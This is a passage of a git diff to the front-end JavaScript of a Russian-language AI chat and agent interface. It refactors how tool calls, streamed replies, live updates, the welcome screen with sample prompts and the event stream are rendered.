+    this.statusKey = '';
+    this.iconName = '';
+  }
 
-  const id = call.id || `idx${call.index}`;
-  const isOpen = openTools.has(id) || (running && name === 'bash');
-  const card = h('div', { class: `tool${isOpen ? ' open' : ''}` });
-  const head = h('div', { class: 'tool-head', onclick: () => { card.classList.toggle('open'); if (card.classList.contains('open')) openTools.add(id); else openTools.delete(id); } },
-    h('span', { text: meta.icon }), h('span', { class: 'tool-name', text: meta.label }), h('span', { class: 'tool-summary', text: summary }), status);
-  const body = h('div', { class: 'tool-body' });
-  if (args) {
-    if (name === 'bash') body.append(h('div', { class: 'label', text: 'Команда' }), highlightPre(args.command || '', 'bash'));
-    else if (name === 'write_file') body.append(h('div', { class: 'label', text: args.path || '' }), highlightPre(String(args.content || '').slice(0, 100000), LANG_BY_EXT[extOf(args.path)]));
-    else if (name === 'edit_file') {
-      body.append(h('div', { class: 'label', text: args.path || '' }),
-        h('pre', { class: 'diff-del', text: String(args.old_text || '').split('\n').map((l) => `- ${l}`).join('\n') }),
-        h('pre', { class: 'diff-add', text: String(args.new_text || '').split('\n').map((l) => `+ ${l}`).join('\n') }));
+  toggle() {
+    const open = !this.el.classList.contains('open');
+    this.el.classList.toggle('open', open);
+    if (open) openTools.add(this.key); else openTools.delete(this.key);
+    this.userToggled = true;
+  }
+
+  update(call, result, live) {
+    const name = call.function?.name || '';
+    const meta = TOOL_META[name] || { icon: 'i-cpu', label: name || 'Инструмент' };
+    if (this.iconName !== meta.icon) { this.iconEl.replaceChildren(icon(meta.icon)); this.iconName = meta.icon; }
+    this.nameEl.textContent = meta.label;
+    const raw = call.function?.arguments || '';
+    const args = safeArgs(raw);
+    const sum = args ? (args.command || args.path || args.text || (args.id != null ? `#${args.id}` : '')) : raw.slice(-120);
+    this.sumEl.textContent = String(sum).split('\n')[0];
+
+    const running = !!live && !result;
+    const ok = result ? result.meta?.ok !== false && !result.meta?.error : null;
+    let st;
+    if (running) st = live.preparing ? 'prep' : 'run';
+    else if (!result) st = 'stopped';
+    else st = ok ? 'ok' : 'fail';
+    const statusKey = `${st}:${result?.meta?.durationMs ?? ''}:${result?.meta?.exitCode ?? ''}`;
+    if (statusKey !== this.statusKey) {
+      this.statusKey = statusKey;
+      if (st === 'prep' || st === 'run') this.statusEl.replaceChildren(h('span', { class: 'spinner' }), st === 'prep' ? 'готовлю' : 'выполняется');
+      else if (st === 'stopped') this.statusEl.replaceChildren(icon('i-stop'), 'прервано');
+      else if (st === 'ok') this.statusEl.replaceChildren(icon('i-check'), result.meta?.durationMs != null ? fmtSec(result.meta.durationMs) : 'готово');
+      else this.statusEl.replaceChildren(icon('i-x'), result?.meta?.exitCode != null ? `код ${result.meta.exitCode}` : 'ошибка');
+      this.statusEl.className = `tool-status ${st === 'ok' ? 'ok' : st === 'fail' || st === 'stopped' ? 'fail' : 'run'}`;
+      this.el.classList.toggle('running', running);
+      this.el.classList.toggle('failed', st === 'fail');
+      // Терминал раскрываем, пока он работает; потом возвращаем, как было.
+      if (!this.userToggled) this.el.classList.toggle('open', openTools.has(this.key) || (st === 'run' && name === 'bash'));
     }
-  } else if (call.function?.arguments) {
-    body.append(h('pre', { text: call.function.arguments.slice(-4000) }));
+
+    if (raw !== this.argsRaw) {
+      this.argsRaw = raw;
+      this.argsEl.replaceChildren();
+      if (args) {
+        if (name === 'bash') this.argsEl.append(h('div', { class: 'label', text: 'Команда' }), highlightPre(args.command || '', 'bash'));
+        else if (name === 'write_file') this.argsEl.append(h('div', { class: 'label', text: args.path || '' }), highlightPre(String(args.content || '').slice(0, 100000), LANG_BY_EXT[extOf(args.path)]));
+        else if (name === 'edit_file') {
+          this.argsEl.append(h('div', { class: 'label', text: args.path || '' }),
+            h('pre', { class: 'diff-del', text: String(args.old_text || '').split('\n').map((l) => `- ${l}`).join('\n') }),
+            h('pre', { class: 'diff-add', text: String(args.new_text || '').split('\n').map((l) => `+ ${l}`).join('\n') }));
+        } else if (name === 'memory_save') this.argsEl.append(h('div', { class: 'label', text: 'Запись' }), h('pre', { text: args.text || '' }));
+      } else if (raw) {
+        this.argsEl.append(h('div', { class: 'label', text: 'Аргументы' }), h('pre', { text: raw.slice(-4000) }));
+      }
+    }
+
+    const output = result ? String(result.content ?? '') : live?.output || live?.progress || '';
+    const showOut = !!(output || (running && !live?.preparing));
+    this.outLabel.classList.toggle('hidden', !showOut);
+    this.outPre.classList.toggle('hidden', !showOut);
+    if (showOut) {
+      this.outLabel.textContent = result ? 'Результат' : 'Вывод';
+      const txt = output || '…';
+      if (this.outPre.textContent !== txt) {
+        const stick = this.outPre.scrollHeight - this.outPre.scrollTop - this.outPre.clientHeight < 30;
+        this.outPre.textContent = txt;
+        if (running && stick) this.outPre.scrollTop = this.outPre.scrollHeight;
+      }
+    }
+    return this;
   }
-  const output = result ? String(result.content ?? '') : live?.output || live?.progress || '';
-  if (output || running) {
-    body.append(h('div', { class: 'label', text: result ? 'Результат' : 'Вывод' }));
-    const pre = h('pre', { class: 'tool-output', text: output || '…' });
-    body.append(pre);
-    if (running) requestAnimationFrame(() => { pre.scrollTop = pre.scrollHeight; });
-  }
-  card.append(head, body);
-  return card;
 }
 
+// ====================== Плавный вывод текста ======================
+/**
+ * Текст ответа появляется равномерно, даже если сеть приносит его рывками:
+ * буфер «догоняется» по кадрам анимации. Готовые абзацы отрисовываются один раз
+ * (с подсветкой кода) и плавно проявляются, перерисовывается только последний абзац.
+ */
+class StreamText {
+  constructor() {
+    this.el = h('div', { class: 'md' });
+    this.stableEl = h('div', { class: 'md-stable' });
+    this.tailEl = h('div', { class: 'md-tail' });
+    this.el.append(this.stableEl, this.tailEl);
+    this.caret = h('span', { class: 'caret' });
+    this.target = '';
+    this.shown = 0;
+    this.stableLen = 0;
+    this.done = false;
+    this.finalized = false;
+    this.lastTail = null;
+  }
+
+  set(text, done) {
+    if (text.length < this.target.length) { this.reset(); }
+    this.target = text;
+    this.done = done;
+    Animator.add(this);
+  }
+
+  reset() {
+    this.stableEl.replaceChildren();
+    this.tailEl.replaceChildren();
+    this.shown = 0;
+    this.stableLen = 0;
+    this.finalized = false;
+  }
+
+  /** Возвращает true, пока есть что показывать. */
+  tick() {
+    const backlog = this.target.length - this.shown;
+    if (backlog <= 0) {
+      if (this.done && !this.finalized) this.finalize();
+      else this.placeCaret();
+      return !this.done ? 'idle' : false;
+    }
+    // Чем больше отставание, тем быстрее догоняем; в конце ответа — ускоряемся.
+    const step = this.done ? Math.max(6, Math.ceil(backlog / 5)) : Math.max(1, Math.ceil(backlog / 12));
+    let next = Math.min(this.target.length, this.shown + step);
+    const code = this.target.charCodeAt(next - 1);
+    if (code >= 0xd800 && code <= 0xdbff) next++; // не рвём суррогатную пару
+    this.shown = next;
+    this.render();
+    return true;
+  }
+
+  render() {
+    const vis = this.target.slice(0, this.shown);
+    const b = stableBoundary(vis);
+    if (b > this.stableLen) {
+      const frag = mdNodes(vis.slice(this.stableLen, b));
+      for (const n of frag.children) n.classList.add('new-block');
+      this.stableEl.append(frag);
+      this.stableLen = b;
+    }
+    const tail = vis.slice(this.stableLen);
+    if (tail !== this.lastTail) {
+      this.lastTail = tail;
+      this.tailEl.replaceChildren(mdNodes(tail, { highlight: false }));
+    }
+    this.placeCaret();
+  }
+
+  placeCaret() {
+    if (this.done && this.shown >= this.target.length) { this.caret.remove(); return; }
+    let host = this.tailEl.lastElementChild || this.stableEl.lastElementChild || this.tailEl;
+    while (host.lastElementChild && !['PRE', 'CODE', 'TABLE', 'BR'].includes(host.lastElementChild.tagName) && !host.lastElementChild.classList.contains('codeblock-head')) {
+      host = host.lastElementChild;
+    }
+    if (host.classList?.contains('codeblock')) host = host.querySelector('code') || host.querySelector('pre');
+    if (this.caret.parentNode !== host || host.lastChild !== this.caret) host.append(this.caret);
+  }
+
+  finalize() {
+    this.finalized = true;
+    const rest = this.target.slice(this.stableLen);
+    if (rest) this.stableEl.append(mdNodes(rest));
+    this.stableLen = this.target.length;
+    this.tailEl.replaceChildren();
+    this.caret.remove();
+  }
+}
+
+/** Граница «готовой» части: последняя пустая строка вне блока кода, после которой нет отступа. */
+function stableBoundary(text) {
+  let inFence = false;
+  let pos = 0;
+  let best = 0;
+  const lines = text.split('\n');
+  for (let i = 0; i < lines.length - 1; i++) {
+    const line = lines[i];
+    if (/^\s{0,3}(```|~~~)/.test(line)) inFence = !inFence;
+    pos += line.length + 1;
+    if (!inFence && line.trim() === '' && i > 0) {
+      const next = lines[i + 1];
+      if (next && !/^\s/.test(next) && !/^(```|~~~)/.test(next) && i + 1 < lines.length - 1) best = pos;
+    }
+  }
+  return best;
+}
+
+const Animator = {
+  set: new Set(),
+  running: false,
+  add(s) { this.set.add(s); if (!this.running) { this.running = true; requestAnimationFrame(() => this.frame()); } },
+  frame() {
+    let active = false;
+    for (const s of this.set) {
+      const r = s.tick();
+      if (r === true) active = true;
+      else if (r === false) this.set.delete(s);
+    }
+    if (active) stickToBottom();
+    if (this.set.size) requestAnimationFrame(() => this.frame()); else this.running = false;
+  },
+};
+
+// ====================== Отрисовка истории ======================
 function usageText(list) {
   let prompt = 0;
   let completion = 0;
@@ -460,68 +855,55 @@ function usageText(list) {
     prompt = Math.max(prompt, u.prompt_tokens || 0);
     completion += u.completion_tokens || 0;
   }
-  return prompt || completion ? `контекст ${fmtNum(prompt)} · ответ ${fmtNum(completion)} ток.` : '';
+  return prompt || completion ? `${fmtNum(prompt)} → ${fmtNum(completion)} ток.` : '';
 }
 
-function renderUser(m, { isLast }) {
+function renderUser(m, { enter = false } = {}) {
   const text = textOf(m.content);
   const imgs = imagesOf(m.content);
   const body = h('div', { class: 'body' });
-  const bubble = h('div', { class: 'bubble', text });
-  body.append(bubble);
+  if (text) body.append(h('div', { class: 'bubble', text }));
   if (imgs.length) body.append(h('div', { class: 'images' }, imgs.map((src) => h('img', { src, alt: 'изображение', onclick: () => showImage(src) }))));
-  const actions = h('div', { class: 'actions' },
-    h('button', { class: 'icon-btn', title: 'Копировать', onclick: () => copyText(text) }, '⧉'),
-    m.id && !state.running ? h('button', { class: 'icon-btn', title: 'Изменить и отправить заново', onclick: () => editMessage(m, body) }, '✎') : null);
-  body.append(actions);
-  void isLast;
-  return h('div', { class: 'msg user' }, h('div', { class: 'avatar', text: '🙂' }), body);
+  body.append(h('div', { class: 'actions' },
+    iconBtn('copy', 'Копировать', (e) => copyText(text, e.currentTarget)),
+    m.id && !state.running ? iconBtn('pencil', 'Изменить и отправить заново', () => editMessage(m, body)) : null));
+  return h('div', { class: `msg user${enter ? ' enter' : ''}` }, body);
 }
 
-function renderAssistantGroup(list, toolResults, { live, isLastGroup }) {
+function reasoningBlock(m, live) {
+  const thinking = live && m.live && !m.content && !(m.tool_calls || []).length;
+  const det = h('details', { class: `reasoning${thinking ? ' thinking' : ''}` },
+    h('summary', {}, icon('i-spark'), h('span', { class: 'label', text: thinking ? 'Размышляет…' : 'Ход мыслей' }), icon('i-chevron-right', 'chev')),
+    h('div', { class: 'reasoning-text', text: m.reasoning }));
+  return det;
+}
+
+function renderAssistantGroup(list, toolResults, { isLastGroup }) {
   const body = h('div', { class: 'body' });
   let fullText = '';
   for (const m of list) {
     if (m.role === 'tool') continue;
-    if (m.meta?.error) {
-      body.append(h('div', { class: 'msg-error' }, `⚠️ ${m.meta.error}`));
-      continue;
-    }
-    if (m.reasoning) {
-      const det = h('details', { class: 'reasoning' }, h('summary', { text: m.live && !m.content && !(m.tool_calls || []).length ? '💭 Размышляет…' : '💭 Ход мыслей' }), h('div', { class: 'reasoning-text', text: m.reasoning }));
-      if (m.live && !m.content && !(m.tool_calls || []).length) det.open = true;
-      body.append(det);
-    }
+    if (m.meta?.error) { body.append(h('div', { class: 'msg-error' }, icon('i-alert'), h('span', { text: m.meta.error }))); continue; }
+    if (m.reasoning) body.append(reasoningBlock(m, false));
     if (m.content) {
-      body.append(renderMarkdown(m.content));
+      body.append(cachedMarkdown(m.id ?? 'x', m.content));
       fullText += (fullText ? '\n\n' : '') + m.content;
     }
-    for (const call of m.tool_calls || []) {
-      const res = toolResults.get(call.id);
-      const liveTool = live ? (live.tools[call.id] || (m.live ? { preparing: true } : null)) : null;
-      body.append(toolCard(call, res, res ? null : liveTool || (live ? { preparing: false } : null)));
+    if ((m.tool_calls || []).length) {
+      const steps = h('div', { class: 'steps' });
+      for (const call of m.tool_calls) steps.append(new ToolCard(call.id).update(call, toolResults.get(call.id), null).el);
+      body.append(steps);
     }
-    if (m.meta?.aborted) body.append(h('div', { class: 'notice', text: '⏹ Ответ остановлен' }));
-  }
-  if (live) {
-    for (const n of live.notices) body.append(h('div', { class: 'notice', text: n }));
-    const lastMsg = list[list.length - 1];
-    const streaming = lastMsg?.live && (lastMsg.content || lastMsg.reasoning || (lastMsg.tool_calls || []).length);
-    const toolRunning = Object.keys(live.tools).length > 0;
-    if (state.running && !streaming && !toolRunning) {
-      body.append(h('div', { class: 'typing' }, h('span'), h('span'), h('span')));
-    }
-  } else {
-    for (const m of list) if (m.meta?.notice) body.append(h('div', { class: 'notice', text: m.meta.notice }));
+    if (m.meta?.aborted) body.append(h('div', { class: 'notice' }, icon('i-stop'), 'Ответ остановлен'));
+    if (m.meta?.notice) body.append(h('div', { class: 'notice' }, icon('i-info'), m.meta.notice));
   }
   const usage = usageText(list);
-  const actions = h('div', { class: `actions${isLastGroup ? ' visible' : ''}` },
-    fullText ? h('button', { class: 'icon-btn', title: 'Копировать ответ', onclick: () => copyText(fullText) }, '⧉') : null,
-    isLastGroup && !state.running ? h('button', { class: 'icon-btn', title: 'Ответить заново', onclick: regenerate }, '↻') : null,
-    isLastGroup && !state.running && list.some((m) => m.meta?.finish === 'length' || (m.tool_calls || []).length) ? h('button', { class: 'icon-btn', title: 'Продолжить', onclick: continueRun }, '⏵') : null,
-    usage ? h('span', { class: 'usage', text: usage }) : null);
-  if (!live || !state.running) body.append(actions);
-  return h('div', { class: 'msg assistant' }, h('div', { class: 'avatar', text: '◆' }), body);
+  body.append(h('div', { class: `actions${isLastGroup ? ' visible' : ''}` },
+    fullText ? iconBtn('copy', 'Копировать ответ', (e) => copyText(fullText, e.currentTarget)) : null,
+    isLastGroup && !state.running ? iconBtn('retry', 'Ответить заново', regenerate) : null,
+    isLastGroup && !state.running && list.some((m) => m.meta?.finish === 'length' || (m.tool_calls || []).length) ? iconBtn('play', 'Продолжить', continueRun) : null,
+    usage ? h('span', { class: 'usage', title: 'Контекст → ответ' }, icon('i-cpu'), usage) : null));
+  return h('div', { class: 'msg assistant' }, h('div', { class: 'avatar' }, logoMark()), body);
 }
 
 function groupMessages(list) {
@@ -537,56 +919,165 @@ function groupMessages(list) {
   return groups;
 }
 
-let renderQueued = false;
-function scheduleRender() {
-  if (renderQueued) return;
-  renderQueued = true;
-  requestAnimationFrame(() => { renderQueued = false; renderThread(); });
-}
+let liveView = null;
 
-function renderThread() {
+function renderThread({ enterLast = false } = {}) {
   const box = $('#messages');
-  const nearBottom = box.scrollHeight - box.scrollTop - box.clientHeight < 120;
+  const nearBottom = box.scrollHeight - box.scrollTop - box.clientHeight < 140;
   const prevScroll = box.scrollTop;
-  if (!state.current && !state.msgs.length) { box.replaceChildren(welcome()); return; }
+  if (!state.current && !state.msgs.length) { box.replaceChildren(welcome()); liveView = null; return; }
   const all = [...state.msgs, ...(state.live ? state.live.msgs : [])];
   const toolResults = new Map(all.filter((m) => m.role === 'tool').map((m) => [m.tool_call_id, m]));
   const thread = h('div', { class: 'thread' });
-  const staticGroups = groupMessages(state.msgs);
-  // Живой ответ продолжает последнюю группу ассистента, если она есть после последнего сообщения пользователя.
-  let liveGroupList = state.live ? state.live.msgs : null;
-  if (liveGroupList && staticGroups.length && staticGroups[staticGroups.length - 1].kind === 'assistant') {
-    const g = staticGroups.pop();
-    liveGroupList = [...g.list, ...liveGroupList];
-  }
-  staticGroups.forEach((g, i) => {
-    const isLast = i === staticGroups.length - 1 && !liveGroupList;
-    thread.append(g.kind === 'user' ? renderUser(g.msg, { isLast }) : renderAssistantGroup(g.list, toolResults, { live: null, isLastGroup: isLast }));
+  const groups = groupMessages(state.msgs);
+  groups.forEach((g, i) => {
+    const isLast = i === groups.length - 1 && !state.live;
+    thread.append(g.kind === 'user' ? renderUser(g.msg, { enter: enterLast && i === groups.length - 1 }) : renderAssistantGroup(g.list, toolResults, { isLastGroup: isLast }));
   });
-  if (liveGroupList) thread.append(renderAssistantGroup(liveGroupList, toolResults, { live: state.live, isLastGroup: true }));
+  if (state.live) {
+    if (!liveView) liveView = new LiveView();
+    thread.append(liveView.el);
+    liveView.sync();
+  } else liveView = null;
   if (!all.length) thread.append(welcome());
   box.replaceChildren(thread);
-  if (state.autoScroll && nearBottom) box.scrollTop = box.scrollHeight;
+  if (state.autoScroll && (nearBottom || enterLast)) box.scrollTop = box.scrollHeight;
   else box.scrollTop = prevScroll;
 }
 
+// ====================== Живой ответ ======================
+class LiveView {
+  constructor() {
+    this.body = h('div', { class: 'body' });
+    this.avatar = h('div', { class: 'avatar busy' }, logoMark());
+    this.el = h('div', { class: 'msg assistant enter' }, this.avatar, this.body);
+    this.steps = []; // по индексу сообщения: {el, reasoning, text, stepsEl, cards}
+    this.footer = h('div');
+    this.body.append(this.footer);
+    this.startedAt = Date.now();
+  }
+
+  block(i) {
+    if (!this.steps[i]) {
+      const b = { el: h('div', { class: 'step' }), cards: new Map() };
+      this.body.insertBefore(b.el, this.footer);
+      this.steps[i] = b;
+    }
+    return this.steps[i];
+  }
+
+  sync() {
+    const L = state.live;
+    if (!L) return;
+    const results = new Map(L.msgs.filter((m) => m.role === 'tool').map((m) => [m.tool_call_id, m]));
+    let idx = 0;
+    for (const m of L.msgs) {
+      if (m.role === 'tool') continue;
+      const b = this.block(idx++);
+      if (m.meta?.error) {
+        if (!b.err) { b.err = h('div', { class: 'msg-error' }, icon('i-alert'), h('span', { text: m.meta.error })); b.el.append(b.err); }
+        continue;
+      }
+      // Размышления
+      if (m.reasoning) {
+        if (!b.reasoning) {
+          b.reasoning = reasoningBlock(m, true);
+          b.reasoning.open = true;
+          b.reasoningText = b.reasoning.querySelector('.reasoning-text');
+          b.reasoningLabel = b.reasoning.querySelector('.label');
+          b.thinkStart = Date.now();
+          b.el.prepend(b.reasoning);
+        }
+        if (b.reasoningText.textContent !== m.reasoning) {
+          b.reasoningText.textContent = m.reasoning;
+          b.reasoningText.scrollTop = b.reasoningText.scrollHeight;
+        }
+        const thinking = m.live && !m.content && !(m.tool_calls || []).length;
+        if (!thinking && b.reasoning.classList.contains('thinking')) {
+          b.reasoning.classList.remove('thinking');
+          b.reasoningLabel.textContent = `Размышлял ${fmtSec(Date.now() - b.thinkStart)}`;
+          b.reasoning.open = false;
+        }
+      }
+      // Текст
+      if (m.content) {
+        if (!b.text) {
+          b.text = new StreamText();
+          if (b.stepsEl) b.el.insertBefore(b.text.el, b.stepsEl); else b.el.append(b.text.el);
+        }
+        b.text.set(m.content, !m.live);
+      }
+      // Инструменты
+      const calls = (m.tool_calls || []).filter(Boolean);
+      if (calls.length) {
+        if (!b.stepsEl) { b.stepsEl = h('div', { class: 'steps' }); b.el.append(b.stepsEl); }
+        calls.forEach((call, ci) => {
+          let card = b.cards.get(ci);
+          if (!card) { card = new ToolCard(`${idx}:${ci}`); b.cards.set(ci, card); b.stepsEl.append(card.el); }
+          const res = results.get(call.id);
+          const liveTool = L.tools[call.id] || (m.live ? { preparing: true } : { preparing: false });
+          card.update(call, res, res ? null : liveTool);
+        });
+      }
+    }
+    // Нижняя строка: уведомления и индикатор
+    const nodes = L.notices.map((n) => h('div', { class: 'notice' }, icon('i-info'), n));
+    const last = L.msgs[L.msgs.length - 1];
+    const streaming = last?.live && (last.content || last.reasoning || (last.tool_calls || []).length);
+    const toolRunning = Object.keys(L.tools).length > 0;
+    if (state.running && !streaming && !toolRunning) {
+      const label = L.msgs.some((m) => m.role === 'tool') ? 'Анализирую результат' : 'Думаю';
+      nodes.push(h('div', { class: 'typing' }, h('span', { class: 'dots' }, h('span'), h('span'), h('span')), h('span', { class: 'label', text: label })));
+    }
+    const key = nodes.map((n) => n.textContent).join('|');
+    if (key !== this.footerKey) { this.footerKey = key; this.footer.replaceChildren(...nodes); }
+    this.avatar.classList.toggle('busy', state.running);
+    stickToBottom();
+  }
+}
+
+let liveQueued = false;
+function scheduleLive() {
+  if (liveQueued) return;
+  liveQueued = true;
+  requestAnimationFrame(() => {
+    liveQueued = false;
+    if (liveView && liveView.el.isConnected) liveView.sync(); else renderThread();
+  });
+}
+
+function stickToBottom() {
+  if (!state.autoScroll) return;
+  const b = $('#messages');
+  b.scrollTop = b.scrollHeight;
+}
+
+// ====================== Приветствие ======================
 function welcome() {
   const agent = currentMode() === 'agent';
   const items = agent ? [
-    ['📊 Анализ данных', 'Сгенерируй тестовый CSV с продажами за год, проанализируй его в pandas и построй график выручки по месяцам в PNG'],
-    ['🌐 Веб-скрапинг', 'Скачай главную страницу news.ycombinator.com, вытащи 10 заголовков со ссылками и сохрани в JSON'],
-    ['🧪 Проект с тестами', 'Создай Python-пакет с функцией проверки ИНН и pytest-тестами, запусти тесты'],
-    ['🛠 Утилита', 'Напиши CLI на Python, который переименовывает фото по дате съёмки из EXIF, и покажи пример'],
+    ['i-chart', 'Анализ данных', 'Сгенерируй тестовый CSV с продажами за год, проанализируй его в pandas и построй график выручки по месяцам в PNG'],
+    ['i-globe', 'Сбор данных', 'Скачай главную страницу news.ycombinator.com, вытащи 10 заголовков со ссылками и сохрани в JSON'],
+    ['i-flask', 'Проект с тестами', 'Создай Python-пакет с функцией проверки ИНН и pytest-тестами, запусти тесты'],
+    ['i-terminal', 'Утилита', 'Напиши CLI на Python, который переименовывает фото по дате съёмки из EXIF, и покажи пример'],
   ] : [
-    ['✍️ Текст', 'Напиши вежливое письмо клиенту о переносе сроков проекта на неделю'],
-    ['🧠 Объяснение', 'Объясни простыми словами, как работает HTTPS'],
-    ['💡 Идеи', 'Предложи 10 идей для пет-проекта на Python'],
-    ['🌍 Перевод', 'Переведи на английский: «Мы рады сообщить о запуске нового продукта»'],
+    ['i-pencil', 'Текст', 'Напиши вежливое письмо клиенту о переносе сроков проекта на неделю'],
+    ['i-bulb', 'Объяснение', 'Объясни простыми словами, как работает HTTPS'],
+    ['i-spark', 'Идеи', 'Предложи 10 идей для пет-проекта на Python'],
+    ['i-type', 'Перевод', 'Переведи на английский: «Мы рады сообщить о запуске нового продукта»'],
   ];
+  const orbit = document.createElementNS(SVG, 'svg');
+  orbit.setAttribute('class', 'orbit');
+  orbit.setAttribute('viewBox', '0 0 100 100');
+  const circ = document.createElementNS(SVG, 'circle');
+  circ.setAttribute('cx', '50'); circ.setAttribute('cy', '50'); circ.setAttribute('r', '48');
+  orbit.append(circ);
   return h('div', { class: 'welcome' },
-    h('h1', { text: agent ? 'Чем заняться агенту?' : 'О чём поговорим?' }),
-    h('p', { text: agent ? 'Агент работает на своём Linux-компьютере: пишет и запускает код, работает с файлами, ставит пакеты. Результаты — в панели 📁.' : 'Обычный чат с моделью без доступа к песочнице.' }),
-    h('div', { class: 'suggestions' }, items.map(([t, p]) => h('div', { class: 'suggestion', onclick: () => { $('#input').value = p; autosize(); $('#input').focus(); } }, h('b', { text: t }), p))));
+    h('div', { class: 'orb' }, orbit, logoMark()),
+    h('h1', {}, agent ? 'Чем ' : 'О чём ', h('span', { class: 'grad', text: agent ? 'займёмся' : 'поговорим' }), '?'),
+    h('p', { text: agent ? 'Агент работает на собственном Linux-компьютере: пишет и запускает код, работает с файлами, ставит пакеты и проверяет результат.' : 'Обычный диалог с моделью, без доступа к песочнице.' }),
+    h('div', { class: 'suggestions' }, items.map(([ic, t, p]) => h('div', { class: 'suggestion', onclick: () => { $('#input').value = p; autosize(); $('#input').focus(); } },
+      h('div', { class: 's-icon' }, icon(ic)), h('div', {}, h('b', { text: t }), h('span', { text: p }))))));
 }
 
 function showImage(src) {
@@ -595,11 +1086,22 @@ function showImage(src) {
 
 $('#messages').addEventListener('scroll', () => {
   const box = $('#messages');
-  const atBottom = box.scrollHeight - box.scrollTop - box.clientHeight < 120;
+  const atBottom = box.scrollHeight - box.scrollTop - box.clientHeight < 80;
   state.autoScroll = atBottom;
   $('#btn-scroll-down').classList.toggle('hidden', atBottom);
-});
-$('#btn-scroll-down').onclick = () => { const b = $('#messages'); b.scrollTop = b.scrollHeight; state.autoScroll = true; };
+  $('.topbar').classList.toggle('scrolled', box.scrollTop > 4);
+}, { passive: true });
+// Если пользователь крутит вверх во время ответа — перестаём прилипать к низу.
+$('#messages').addEventListener('wheel', (e) => { if (e.deltaY < 0) state.autoScroll = false; }, { passive: true });
+$('#messages').addEventListener('touchmove', () => {
+  const box = $('#messages');
+  if (box.scrollHeight - box.scrollTop - box.clientHeight > 80) state.autoScroll = false;
+}, { passive: true });
+$('#btn-scroll-down').onclick = () => {
+  const b = $('#messages');
+  state.autoScroll = true;
+  b.scrollTo({ top: b.scrollHeight, behavior: 'smooth' });
+};
 
 // ====================== Открытие чата и поток событий ======================
 function newChatScreen() {
@@ -613,16 +1115,18 @@ function newChatScreen() {
   renderThread();
   updateComposer();
   renderConvList();
-  $('#input').focus();
+  if (innerWidth > 860) $('#input').focus();
 }
 
 async function openConversation(id, { keepScroll = false } = {}) {
   closeStream();
   let d;
   try { d = await api(`/conversations/${id}`); } catch (e) { toast(e.message, 'error'); newChatScreen(); return; }
+  const switched = state.current?.id !== id;
   state.current = d.conversation;
   state.msgs = d.messages;
   state.live = null;
+  liveView = null;
   state.running = d.running;
   if (location.pathname !== `/c/${id}`) history.pushState(null, '', `/c/${id}`);
   if (d.running) {
@@ -640,45 +1144,67 @@ async function openConversation(id, { keepScroll = false } = {}) {
   updateComposer();
   renderConvList();
   closeSidebar();
+  if (switched) state.filesDir = '/workspace';
   if (state.filesOpen && currentMode() === 'agent') loadFiles(state.filesDir).catch(() => {});
 }
 
 function startLive() {
-  state.live = { msgs: [], tools: {}, notices: [], active: false };
+  state.live = { msgs: [], tools: {}, notices: [] };
   state.lastSeq = -1;
 }
 
 function closeStream() {
-  if (state.es) { state.es.close(); state.es = null; }
+  if (state.stream) { state.stream.abort(); state.stream = null; }
 }
 
-function openStream(from) {
+/** Поток событий ответа (SSE через fetch: можно передать токен Mini App в заголовке). */
+async function openStream(from) {
   closeStream();
+  const ctrl = new AbortController();
+  state.stream = ctrl;
   const convId = state.current.id;
-  const es = new EventSource(`/api/conversations/${convId}/events?from=${from}`);
-  state.es = es;
-  es.onmessage = (e) => {
-    let ev;
-    try { ev = JSON.parse(e.data); } catch { return; }
-    if (state.current?.id !== convId) return;
-    if (ev.seq >= 0 && ev.seq <= state.lastSeq) return;
-    if (ev.seq >= 0) state.lastSeq = ev.seq;
-    handleEvent(ev);
-  };
-  es.onerror = () => {
-    es.close();
-    if (state.es !== es) return;
-    state.es = null;
-    if (!state.running || state.current?.id !== convId) return;
-    setTimeout(async () => {
-      if (state.current?.id !== convId || !state.running) return;
-      try {
-        const d = await api(`/conversations/${convId}`);
-        if (!d.running) { finishRun(); return; }
-        openStream(state.lastSeq + 1);
-      } catch { /* onConnectionLost сам переподключит */ }
-    }, 1500);
-  };
+  let ended = false;
+  try {
+    const res = await fetch(`/api/conversations/${convId}/events?from=${from}`, { headers: authHeaders(), signal: ctrl.signal, cache: 'no-store' });
+    if (!res.ok || !res.body) throw new Error(String(res.status));
+    const reader = res.body.getReader();
+    const dec = new TextDecoder();
+    let buf = '';
+    for (;;) {
+      const { value, done } = await reader.read();
+      if (done) break;
+      buf += dec.decode(value, { stream: true });
+      let i;
+      while ((i = buf.indexOf('\n\n')) >= 0) {
+        const chunk = buf.slice(0, i);
+        buf = buf.slice(i + 2);
+        for (const line of chunk.split('\n')) {
+          if (!line.startsWith('data: ')) continue;
+          let ev;
+          try { ev = JSON.parse(line.slice(6)); } catch { continue; }
+          if (state.current?.id !== convId) return;
+          if (ev.seq >= 0 && ev.seq <= state.lastSeq) continue;
+          if (ev.seq >= 0) state.lastSeq = ev.seq;
+          if (ev.type === 'run_end' || ev.type === 'idle') ended = true;
+          handleEvent(ev);
+        }
+      }
+    }
+  } catch {
+    if (ctrl.signal.aborted) return;
+  }
+  if (state.stream !== ctrl) return;
+  state.stream = null;
+  if (ended || !state.running || state.current?.id !== convId) return;
+  // Соединение оборвалось посреди ответа — переподключаемся с того же места.
+  setTimeout(async () => {
+    if (state.current?.id !== convId || !state.running || state.stream) return;
+    try {
+      const d = await api(`/conversations/${convId}`);
+      if (!d.running) { finishRun(); return; }
+      openStream(state.lastSeq + 1);
+    } catch { /* onConnectionLost переподключит */ }
+  }, 1200);
 }
 
 let filesRefreshTimer;
@@ -691,7 +1217,6 @@ function handleEvent(ev) {
     case 'idle': finishRun(); return;
     case 'assistant_start':
       L.msgs.push({ role: 'assistant', content: '', reasoning: '', tool_calls: [], live: true, meta: {} });
-      L.active = true;
       break;
     case 'delta': {
       const m = lastLive();
@@ -711,7 +1236,6 @@ function handleEvent(ev) {
         m.tool_calls = d.toolCalls || [];
         m.meta = { usage: d.usage, finish: d.finish, aborted: d.aborted };
       }
-      L.active = false;
       break;
     }
     case 'tool_start': L.tools[d.id] = { output: '', progress: '' }; break;
@@ -732,11 +1256,11 @@ function handleEvent(ev) {
     case 'files_changed':
       if (state.filesOpen) { clearTimeout(filesRefreshTimer); filesRefreshTimer = setTimeout(() => loadFiles(state.filesDir).catch(() => {}), 400); }
       break;
-    case 'memory_changed': toast('🧠 Агент изменил долговременную память — её можно проверить в разделе «Память»'); break;
+    case 'memory_changed': toast('Агент обновил долговременную память'); break;
     case 'run_end': finishRun(); return;
     default: break;
   }
-  scheduleRender();
+  scheduleLive();
 }
 
 async function finishRun() {
